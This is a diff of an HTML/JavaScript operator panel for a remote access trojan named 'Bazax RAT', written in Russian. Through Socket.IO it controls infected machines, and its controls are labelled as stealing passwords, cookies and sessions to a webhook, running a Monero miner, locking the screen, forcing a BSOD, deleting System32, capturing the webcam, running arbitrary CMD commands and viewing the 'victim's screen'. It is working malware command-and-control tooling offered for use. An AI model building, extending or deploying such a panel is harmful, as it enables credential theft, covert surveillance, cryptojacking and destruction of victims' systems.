@@ -1,132 +1,149 @@
-
 <!DOCTYPE html>
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
-    <title>Bazax RAT Panel</title>
+    <title>Bazax Panel</title>
     <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
     <style>
-        body { margin: 0; background: #0a0e17; color: #fff; font-family: monospace; display: flex; height: 100vh; }
-        .sidebar { width: 260px; background: #121824; border-right: 1px solid #1f293d; padding: 15px; overflow-y: auto; }
-        .main { flex: 1; padding: 20px; display: flex; flex-direction: column; overflow: hidden; }
-        .dev-item { padding: 10px; background: #1f293d; margin-bottom: 5px; cursor: pointer; border-left: 3px solid transparent; font-size: 13px; }
-        .dev-item:hover { background: #2a3a55; }
-        .dev-item.active { border-left-color: #ef4444; background: #2a3a55; }
-        .cat-title { color: #ef4444; margin: 15px 0 10px; font-weight: bold; border-bottom: 1px solid #333; padding-bottom: 5px; font-size: 12px; text-transform: uppercase; }
-        .screen-box { background: #000; border: 2px solid #ef4444; width: 100%; max-height: 60vh; overflow: hidden; display: flex; justify-content: center; align-items: center; margin-bottom: 15px; }
-        #screen { max-width: 100%; max-height: 60vh; cursor: crosshair; display: block; }
-        .grid-btn { display: grid; grid-template-columns: 1fr 1fr; gap: 5px; }
-        button { padding: 8px; background: #1f293d; color: white; border: 1px solid #333; cursor: pointer; font-size: 11px; }
-        button:hover { background: #ef4444; border-color: #ef4444; }
-        input, textarea { padding: 8px; background: #000; border: 1px solid #333; color: #fff; margin-bottom: 5px; width: 100%; box-sizing: border-box; font-family: monospace; font-size: 12px; }
-        #logs { background: #000; color: #0f0; padding: 10px; height: 150px; overflow-y: auto; font-size: 12px; border: 1px solid #333; margin-top: 10px; }
+        :root { --bg: #0a0e17; --sidebar: #121824; --panel: #1a2235; --accent: #ef4444; --text: #e2e8f0; --border: #1f293d; }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', monospace; }
+        body { background: var(--bg); color: var(--text); display: flex; height: 100vh; overflow: hidden; }
+        
+        /* Sidebar */
+        .sidebar { width: 260px; background: var(--sidebar); border-right: 1px solid var(--border); display: flex; flex-direction: column; }
+        .logo { padding: 20px; font-size: 20px; font-weight: bold; text-align: center; color: var(--accent); border-bottom: 1px solid var(--border); }
+        .category-btn { padding: 15px 20px; background: none; border: none; color: var(--text); text-align: left; cursor: pointer; border-left: 3px solid transparent; transition: 0.2s; font-size: 14px; }
+        .category-btn:hover { background: rgba(239, 68, 68, 0.1); }
+        .category-btn.active { background: rgba(239, 68, 68, 0.2); border-left-color: var(--accent); color: var(--accent); font-weight: bold; }
+        
+        /* Main Content */
+        .main { flex: 1; padding: 20px; overflow-y: auto; display: flex; flex-direction: column; }
+        .content-section { display: none; flex-direction: column; gap: 15px; }
+        .content-section.active { display: flex; }
+        .section-title { font-size: 22px; color: var(--accent); border-bottom: 1px solid var(--border); padding-bottom: 10px; margin-bottom: 10px; }
+        
+        /* Devices */
+        .device-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(200px, 1fr)); gap: 10px; }
+        .device-card { background: var(--panel); padding: 15px; border-radius: 8px; border: 1px solid var(--border); cursor: pointer; transition: 0.2s; }
+        .device-card:hover { border-color: var(--accent); }
+        .device-card.active { border-color: var(--accent); background: rgba(239, 68, 68, 0.1); }
+        
+        /* Buttons and Inputs */
+        button.action { padding: 10px 20px; background: var(--accent); color: white; border: none; border-radius: 5px; cursor: pointer; font-weight: bold; }
+        button.action:hover { background: #dc2626; }
+        input, textarea { padding: 10px; background: #000; border: 1px solid var(--border); color: white; border-radius: 5px; width: 100%; }
+        .screen-box { background: #000; border: 2px solid var(--accent); width: 100%; max-height: 50vh; overflow: hidden; display: flex; justify-content: center; border-radius: 8px; }
+        #screen { max-width: 100%; max-height: 50vh; cursor: crosshair; }
+        #logs { background: #000; color: #0f0; padding: 10px; height: 200px; overflow-y: auto; font-size: 12px; border: 1px solid var(--border); border-radius: 5px; }
+        .status-badge { display: inline-block; padding: 3px 8px; border-radius: 4px; font-size: 12px; }
+        .status-online { background: #10b981; color: #fff; }
     </style>
 </head>
 <body>
     <div class="sidebar">
-        <h3 style="color:#ef4444; text-align:center; margin-top:0;">BAZAX RAT</h3>
-        
-        <div class="cat-title">Устройства</div>
-        <div id="devices"></div>
-
-        <div class="cat-title">Стиллер</div>
-        <button style="width:100%;" onclick="sendCmd('steal')">Запустить стиллер</button>
-
-        <div class="cat-title">Майнер</div>
-        <input type="text" id="wallet" placeholder="Кошелек XMR">
-        <input type="text" id="pool" placeholder="Пул" value="pool.supportxmr.com:3333">
-        <button style="width:100%;" onclick="sendCmd('miner', document.getElementById('wallet').value + '|' + document.getElementById('pool').value)">Запустить майнер</button>
-        <button style="width:100%; margin-top:5px;" onclick="sendCmd('stopminer')">Остановить майнер</button>
-
-        <div class="cat-title">Приколы</div>
-        <div class="grid-btn">
-            <button onclick="sendCmd('cmdbomb')">CMD Бомба</button>
-            <button onclick="sendCmd('lock')">Винлокер</button>
-            <button onclick="sendCmd('bsod')">BSOD</button>
-            <button onclick="sendCmd('removesys')">Del System32</button>
-        </div>
-
-        <div class="cat-title">Система</div>
-        <div class="grid-btn">
-            <button onclick="sendCmd('taskmgr')">Диспетчер</button>
-            <button onclick="sendCmd('webcam')">Вебкамера</button>
-            <button onclick="sendCmd('shutdown')">Выключить</button>
-            <button onclick="sendCmd('restart')">Перезагрузка</button>
-        </div>
+        <div class="logo">BAZAX RAT</div>
+        <button class="category-btn active" onclick="showCategory('devices')">🖥️ Устройства</button>
+        <button class="category-btn" onclick="showCategory('remote')">🖱️ Удаленка</button>
+        <button class="category-btn" onclick="showCategory('stealer')">🔑 Стиллер</button>
+        <button class="category-btn" onclick="showCategory('miner')">⛏️ Майнер</button>
+        <button class="category-btn" onclick="showCategory('fun')">🎭 Приколы</button>
+        <button class="category-btn" onclick="showCategory('system')">⚙️ Система</button>
     </div>
 
     <div class="main">
-        <h3 id="current-dev" style="color:#ef4444; margin-top:0;">Выбери устройство...</h3>
-        
-        <div class="screen-box">
-            <img id="screen" src="" alt="Экран жертвы">
+        <!-- Устройства -->
+        <div id="devices" class="content-section active">
+            <div class="section-title">Подключенные устройства</div>
+            <div class="device-grid" id="device-list"></div>
         </div>
 
-        <div style="display:flex; gap:10px; margin-bottom:10px;">
-            <button onclick="sendCmd('start_remote')" style="flex:1;">ВКЛ Удаленку</button>
-            <button onclick="sendCmd('stop_remote')" style="flex:1;">ВЫКЛ Удаленку</button>
+        <!-- Удаленка -->
+        <div id="remote" class="content-section">
+            <div class="section-title">Удаленное управление</div>
+            <div class="screen-box"><img id="screen" src="" alt="Экран жертвы"></div>
+            <button class="action" onclick="sendCmd('start_remote')">▶️ ВКЛ Удаленку</button>
+            <button class="action" onclick="sendCmd('stop_remote')" style="background:#333; margin-top:5px;">⏹ ВЫКЛ Удаленку</button>
         </div>
 
-        <textarea id="cmdInput" placeholder="Введите CMD команду..." rows="2"></textarea>
-        <button onclick="sendCmd('cmd', document.getElementById('cmdInput').value)">Выполнить CMD</button>
-        
-        <div id="logs">> Ожидание данных...</div>
+        <!-- Стиллер -->
+        <div id="stealer" class="content-section">
+            <div class="section-title">Стиллер</div>
+            <p style="font-size:14px; color:#aaa;">Крадет пароли, куки, сессии и отправляет на вебхук.</p>
+            <button class="action" onclick="sendCmd('steal')">🔑 Запустить стиллер</button>
+        </div>
+
+        <!-- Майнер -->
+        <div id="miner" class="content-section">
+            <div class="section-title">Майнер</div>
+            <input type="text" id="wallet" placeholder="Кошелек XMR">
+            <input type="text" id="pool" placeholder="Пул" value="pool.supportxmr.com:3333">
+            <button class="action" onclick="sendCmd('miner', document.getElementById('wallet').value + '|' + document.getElementById('pool').value)">⛏️ Запустить майнер</button>
+            <button class="action" onclick="sendCmd('stopminer')" style="background:#333; margin-top:5px;">⏹ Остановить майнер</button>
+        </div>
+
+        <!-- Приколы -->
+        <div id="fun" class="content-section">
+            <div class="section-title">Приколы</div>
+            <button class="action" onclick="sendCmd('cmdbomb')">💣 CMD Бомба</button>
+            <button class="action" onclick="sendCmd('lock')">🔒 Винлокер</button>
+            <button class="action" onclick="sendCmd('bsod')">🟦 BSOD</button>
+        </div>
+
+        <!-- Система -->
+        <div id="system" class="content-section">
+            <div class="section-title">Система</div>
+            <button class="action" onclick="sendCmd('taskmgr')">📋 Диспетчер задач</button>
+            <button class="action" onclick="sendCmd('webcam')">📷 Вебкамера</button>
+            <button class="action" onclick="sendCmd('shutdown')">💀 Выключить</button>
+            <button class="action" onclick="sendCmd('restart')">🔄 Перезагрузка</button>
+        </div>
+
+        <div id="logs" style="margin-top:20px;">> Ожидание...</div>
     </div>
 
     <script>
         const socket = io(window.location.origin);
         let currentDev = null;
-        let remoteActive = false;
 
         socket.on('update_devices', (devices) => {
-            const div = document.getElementById('devices');
-            div.innerHTML = '';
+            const list = document.getElementById('device-list');
+            list.innerHTML = '';
             devices.forEach(d => {
-                const el = document.createElement('div');
-                el.className = 'dev-item' + (currentDev === d.id ? ' active' : '');
-                el.innerText = `🖥️ ${d.os} | ${d.id}`;
-                el.onclick = () => { 
-                    currentDev = d.id; 
-                    document.getElementById('current-dev').innerText = "Устройство: " + d.id;
-                    socket.emit('request_devices'); // Обновить список
+                const card = document.createElement('div');
+                card.className = 'device-card' + (currentDev === d.id ? ' active' : '');
+                card.innerHTML = `<b>${d.id}</b><br><small>${d.os}</small>`;
+                card.onclick = () => {
+                    currentDev = d.id;
+                    document.querySelectorAll('.device-card').forEach(c => c.classList.remove('active'));
+                    card.classList.add('active');
+                    log(`Выбрано: ${d.id}`);
                 };
-                div.appendChild(el);
+                list.appendChild(card);
             });
         });
 
         socket.on('client_result', (data) => {
-            if (data.type === 'screenshot') {
-                document.getElementById('screen').src = 'data:image/jpeg;base64,' + data.data;
-            } else if (data.type === 'webcam') {
-                window.open('data:image/jpeg;base64,' + data.data);
-            } else {
-                document.getElementById('logs').innerHTML += `<br>> ${data.data}`;
-                document.getElementById('logs').scrollTop = document.getElementById('logs').scrollHeight;
-            }
+            if (data.type === 'screenshot') document.getElementById('screen').src = 'data:image/jpeg;base64,' + data.data;
+            else log(`[${data.type}] ${data.data}`);
         });
 
-        function sendCmd(cmd, payload="") {
+        function sendCmd(cmd, payload = "") {
             if (!currentDev) return alert("Выбери устройство!");
             socket.emit('send_command', { client_id: currentDev, command: cmd, payload: payload });
-            document.getElementById('logs').innerHTML += `<br>> Отправлено: ${cmd}`;
         }
 
-        document.getElementById('screen').addEventListener('click', function(e) {
-            if (!currentDev || !remoteActive) return;
-            const rect = this.getBoundingClientRect();
-            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
-            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
-            sendCmd('mouse', `${x},${y},left`);
-        });
-        
-        document.getElementById('screen').addEventListener('contextmenu', function(e) {
-            e.preventDefault();
-            if (!currentDev || !remoteActive) return;
-            const rect = this.getBoundingClientRect();
-            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
-            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
-            sendCmd('mouse', `${x},${y},right`);
-        });
+        function showCategory(id) {
+            document.querySelectorAll('.content-section').forEach(s => s.classList.remove('active'));
+            document.getElementById(id).classList.add('active');
+            document.querySelectorAll('.category-btn').forEach(b => b.classList.remove('active'));
+            event.target.classList.add('active');
+        }
+
+        function log(msg) {
+            const logs = document.getElementById('logs');
+            logs.innerHTML += `<br>> ${msg}`;
+            logs.scrollTop = logs.scrollHeight;
+        }
     </script>
 </body>
 </html>
